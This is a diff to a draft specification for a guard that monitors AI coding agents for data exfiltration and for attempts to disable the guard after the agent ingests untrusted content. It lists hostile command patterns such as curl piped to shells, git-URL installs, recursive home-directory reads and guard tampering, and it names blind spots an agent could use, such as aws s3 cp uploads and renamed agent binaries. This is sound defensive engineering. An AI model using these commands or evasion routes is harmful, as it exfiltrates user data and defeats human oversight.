@@ -3,7 +3,7 @@
 > **STATUS: DRAFT v0.1 — NOT RATIFIED, NOT MEASURED.** This document describes
 > an experimental detection method and the event fields, session facts and
 > decision log it needs. The TypeScript engine implements it. The Python engine
-> does not. No detection or false-positive figure exists for it yet. The eight
+> does not. No detection or false-positive figure exists for it yet. The nine
 > rules that use it are in `rules-preview/flow`, outside the rule set: nothing
 > loads them unless an operator asks. Do not cite this method as a capability
 > of ATR until measured results are published.
@@ -142,11 +142,11 @@ Session facts are **derived facts only**. A facts document MUST NOT contain a
 prompt, a command, a path, a URL, a tool's output or a tool's description. It
 contains classes, canonical hosts and addresses the user named, hashes,
 counters and timestamps. The reference implementation's document, schema
-version 4:
+version 5:
 
 | Fact | Content |
 |------|---------|
-| `userDestinations` | Canonical hosts and email addresses found in user prompts (§5.3). |
+| `userDestinations` | Canonical hosts, email addresses and code-forge repositories found in user prompts (§5.3). |
 | `userTerms` | What the user's prompts named: a per-session random key and a Bloom filter of the keyed, normalized word runs (§5.6). |
 | `taints` | One mark per ingestion of untrusted content: hash of the event id, provenance class, tool class, timestamp, position in the session (§5.2). At most 256; the newest mark of each provenance is never dropped. |
 | `sensitiveReads` | Per class of sensitive resource: first and last read (time and position), count (§5.5). |
@@ -275,6 +275,16 @@ look unrequested. The one thing held back is a bare name whose last label is a
 common file extension (`notes.md`, `main.py`, `deploy.sh`). Written as a URL,
 such a host is read.
 
+**Repositories on code forges.** On github.com, gitlab.com, bitbucket.org,
+codeberg.org, gitea.com, git.sr.ht and huggingface.co, a write goes to a
+repository, not just to the host, and everyone has one there. A prompt's
+links and `git@` addresses on those hosts are also recorded as repository keys
+(`github.com/owner/repo`), and an `owner/repo` written out (not a file path) as
+`*/owner/repo`, which matches that repository on any forge. A write to a forge
+(an issue, a comment, a push, a release, an API call that sends) is named only
+when its repository is one of these, or one of the workspace's own remotes. A
+named forge host still exempts what is only read from it.
+
 ### 5.4 Destinations of a tool call
 
 | Tool class | How destinations are found |
@@ -326,8 +336,15 @@ A call whose destination is somewhere this reader does not follow gets an
 - a script piped into a shell or an interpreter (`... | sh`, `... | python3`,
   `... | source /dev/stdin`), and a script assembled at run time from a file
   or a download (`sh -c "$(curl ...)"`, `eval "$(cat f)"`, `bash <<< "$(cat
-  f)"`, `sh <(cat f)`); one assembled from a local program's own output
-  (`eval "$(ssh-agent -s)"`) is not;
+  f)"`, `sh <(cat f)`, `eval "$(direnv hook bash)"`). One form is exempt:
+  `eval "$(ssh-agent -s)"` exactly, with `ssh-agent` found on the PATH,
+  nothing piped and nothing else in the substitution;
+- a package installed or run from somewhere other than a registry: a git URL
+  (`git+https://...`), a forge shorthand (`github:owner/repo`, or `owner/repo`
+  for npm), a tarball or wheel URL, a path outside the project
+  (`/...`, `~/...`, `../...`), `uvx --from`, `cargo install --git`. Installing
+  it runs its code. A registry install (`npm install`, `pip install requests`)
+  is not one;
 - arguments that reach a network program or a shell through `xargs`, `curl -K`,
   `wget -i`;
 - a command of the call's own run inside a container (`docker run IMAGE CMD`,
@@ -481,16 +498,27 @@ reported as `guard_off:<reason>`.
   show the result (a copy or move over it, `sed -i`, `jq ... > tmp && mv`),
   because what the file says afterwards cannot be read.
 - To the guard itself: any command that touches the guard's state directory
-  other than to list it (move, `chmod`, delete, write, a glob that can match
-  it, a `cd` into it, inline code that names it) is `session_facts_tampered`;
-  reading a facts file (Read, Grep, `cat`, inline code; listing the directory
-  and reading the decision log are not reading facts) is `session_facts_read`,
-  because the file holds the key and the filter with which a reader could
-  test offline what the user typed; changing or removing the program a hook
+  other than to list it (move, `chmod`, delete, write, a `cd` into it, inline
+  code that names it), or removes or changes the permissions of a directory
+  that holds it, plainly, by a glob (`rm -rf ~/.a*`), by `find -delete` or
+  `-exec chmod|touch|rm`, or by inline code (`shutil.rmtree`, `os.chmod`), is
+  `session_facts_tampered`; reading a facts file (Read, Grep, `cat`, `cp`,
+  `tar`, a glob that reaches it, `find -exec cat`, inline code; listing the
+  directory and reading the decision log are not reading facts), or a
+  recursive read rooted between the home directory and the state, is
+  `session_facts_read`, because the file holds the key and the filter with
+  which a reader could test offline what the user typed; a recursive read
+  rooted at the home directory or higher (`grep -r ~`, `rg -uu /`, `rsync -a
+  ~/`, `zip -r x ~`, the Grep tool on `~`) passes through the facts as well
+  and is `session_facts_scanned`; changing or removing the program a hook
   runs to start the guard (its script, the Node.js binary it runs on, or a
-  directory that holds either, including `nvm uninstall` of that version and
-  a global reinstall of the package), or the `node_modules/.bin` entry an
-  `npx` hook would run, is `guard_program_replaced`; uninstalling the package
+  directory that holds either, by name, glob, `find -delete` or inline code;
+  a version manager removing that version; `brew uninstall node`, and `brew
+  upgrade`, `cleanup` or `reinstall` when the registered path is a
+  version-specific `Cellar` one; a global reinstall of the package), or the
+  `node_modules/.bin` entry an `npx` hook would run, is
+  `guard_program_replaced`. Naming the package folder (running or reading the
+  CLI from it) is not; uninstalling the package
   is `guard_uninstalled`; `ATR_*` variables that switch the guard off or move
   its state are `atr_blocking_off`.
 - By starting another agent: an agent CLI given a flag that drops its own
@@ -508,9 +536,22 @@ count. A settings file written whole without the guard's hook counts as
 removing the hook only when the host can read the file and it has the hook
 now (`atr guard` reads it).
 
-The four reasons that concern the guard itself (`session_facts_tampered`,
-`session_facts_read`, `guard_program_replaced`, `guard_uninstalled`) make
-ATR-2026-98004 deny in any session; the others only after untrusted content.
+- To the guard's own hook entries: an edit of a settings file that, compared
+  entry by entry with the file as it is now, leaves one of the guard's entries
+  missing or changed in event, matcher or command (a matcher narrowed, the
+  entry moved to another event, `true ||` in front, `--no-session-facts`,
+  `--facts-only` or `--no-blocking` added, the rule directory changed), or
+  leaves the file unparsable, is `guard_hook_weakened`; so is a shell rewrite
+  of a settings file that holds them now, whose result cannot be read. New
+  guard entries may be added.
+
+The reasons that concern the guard itself (`session_facts_tampered`,
+`session_facts_read`, `guard_program_replaced`, `guard_uninstalled`,
+`guard_hook_weakened`) make ATR-2026-98004 deny in any session;
+`session_facts_scanned` makes ATR-2026-98009 ask in any session; the others
+deny only after untrusted content. The deny message tells the user to make
+the change by hand if they mean it: a change to the guard that the user asked
+the agent for is denied all the same, by design.
 
 ### 5.6 What the user named
 
@@ -836,8 +877,15 @@ reported: the evaluation's `unrecorded` lists the kinds of fact lost
 (`taint:web`, `user_prompt`, `sensitive_read:env_file`, `file_written`,
 `git_remote_change`, `tool_description`), `atr guard` prints them as
 `atr_flow_unrecorded` and on stderr, and the decision log gets an
-`unrecorded` record when it can be written. A facts-only process (§3.1) under
-a held-shut store blocks nothing, and this report is how its loss is seen.
+`unrecorded` record when it can be written. The kinds are also appended,
+outside the lock, to a journal next to the facts file (and, when the session
+directory cannot take it, in a sibling `<sessions>-journal` directory, which
+is part of the guard's state). The next update that gets the lock folds them
+in before it evaluates, each in the direction that asks: a taint mark, a
+sensitive read, the word record marked as missing forms, the written-file
+list marked as overflowed, a remote change. When no journal can be written,
+`unrecorded` ends with `journal_failed`; the store is then closed in both
+places, and the next tool call is `store_blocked` and asks under `--blocking`.
 
 So by default a store that cannot be used switches flow rules off for that
 event and says so, and nothing more. That is the fail-open default, stated
@@ -955,10 +1003,26 @@ An archive extracted, a patch applied or a repository cloned in a marked
 session makes every later run in that directory ask, including the project's
 own test command.
 
-**Not every program is read.** Cloud CLIs (`aws s3 cp`, `gsutil`, `az`),
-PowerShell cmdlets, database clients, a shell function or alias defined in the
-command, and a socket opened from inline code with the host in pieces have no
-reader. They are covered only when a whole argument is a URL.
+**Not every program is read.** Cloud CLIs (`aws s3 cp`, `aws s3 sync`,
+`gsutil`, `gcloud storage`, `az storage`, `rclone`), PowerShell cmdlets,
+database clients, a shell function or alias defined in the command, and a
+socket opened from inline code with the host in pieces have no reader. They
+are covered only when a whole argument is a URL. `aws s3 cp secret
+s3://bucket/` is an ordinary way to move data out and is not seen: a
+measurement of these rules has to report it as a blind spot, not as a miss
+of the method.
+
+**Agents started without their name on the command line are not seen.**
+`claude` behind an alias, copied to another name (`cp $(which claude) ./c &&
+./c`), started by `osascript -e 'tell app "Terminal" to do script "claude
+..."'` or `open -a Terminal`, or driven through an agent SDK from inline
+code, is not an agent launch here.
+
+**Registry installs run code and do not mark the session.** `npm install`,
+`pip install` and the like run lifecycle scripts and build backends from the
+registry, and what those print reaches the model. Marking every install would
+mark every session. A package from a git URL, a forge shorthand, a tarball or
+a path outside the project is asked about (§5.4); a registry package is not.
 
 **Exfiltration through an allowed channel is missed.** The workspace's
 existing git remote, this machine, and any host the user named are exempt by
@@ -1020,9 +1084,12 @@ even with the filter full (§5.6), so a check on an account, handle or target
 misses that share. A prompt of more than 500,000 characters, a session past
 640,000 recorded forms, and facts migrated from an earlier schema make those
 checks ask about values from the unrecorded text; `namedRecord` in the
-evaluation says when. Hosts and addresses in a prompt are read from its first
-200,000 characters only; one named after that is not recorded, and a call to it
-is asked about.
+evaluation says when. This lasts for the session: after one paste of more
+than 500,000 characters, ATR-2026-98006 asks on every destructive, financial
+or access-changing call whose target is not in the part that was recorded,
+once untrusted content is in. Hosts
+and addresses in a prompt are read from its first 200,000 characters only;
+one named after that is not recorded, and a call to it is asked about.
 
 **The strict retrieval rule asks often.** ATR-2026-98007 treats a plain fetch
 of an unnamed host as worth asking about. In a session that searches and reads
@@ -1139,10 +1206,14 @@ for an event that has no guard entry, and changes no other hook.
   `atr init` refuses (writes nothing, and says to install the package
   globally) when the CLI is inside the project directory, where the agent can
   rewrite it, or in a package runner's temporary cache (npx, pnpm dlx, bunx,
-  yarn dlx) or the system's temporary directory, where it does not last. A
-  wrapper at a fixed per-user location, which would survive an upgrade, is
-  not implemented (§11.20). The running guard knows both paths and treats a
-  call that changes or removes them as switching it off (§5.5).
+  yarn dlx) or the system's temporary directory, where it does not last. The
+  Node.js path registered is one that survives an upgrade when there is one:
+  Homebrew's `opt/node/bin/node` (or `bin/node`) link instead of the
+  `Cellar` path, and the shims of asdf, mise and Volta. nvm and fnm have none;
+  their versioned path is registered, and removing that version is caught. A
+  wrapper at a fixed per-user location is not implemented (§11.20). The
+  running guard knows both paths and treats a call that changes or removes
+  them as switching it off (§5.5).
 - **What the added entries do.** They are written with `--facts-only` (§3.1):
   they keep session facts and evaluate flow rules, and the pattern rules do
   not judge prompts or tool results. `atr init --scan-all-events` writes them
@@ -1155,7 +1226,7 @@ gain the missing events and the absolute path on the next run.
 
 ## 11. Open questions
 
-1. **Where the rules live.** The eight rules are in `rules-preview/flow`,
+1. **Where the rules live.** The nine rules are in `rules-preview/flow`,
    `status: experimental`, `maturity: draft`, with provisional ids. They are
    not loaded by default: an operator adds them with `--extra-rules`, a host
    passes them to the engine. The alternative was to put them in `rules/`.
@@ -1227,5 +1298,7 @@ gain the missing events and the absolute path on the next run.
     starts would let their events fall under the same facts, and the ask
     would not be needed.
 20. **A stable path for the hook.** The hook entries hold the absolute path of
-    one installation. A wrapper at a fixed per-user location that `atr init`
-    maintains would survive an upgrade that moves the package.
+    one installation, with Node.js through an upgrade-stable link where one
+    exists. A wrapper at a fixed per-user location that `atr init` maintains
+    would also survive an upgrade that moves the package or an nvm version
+    being removed.
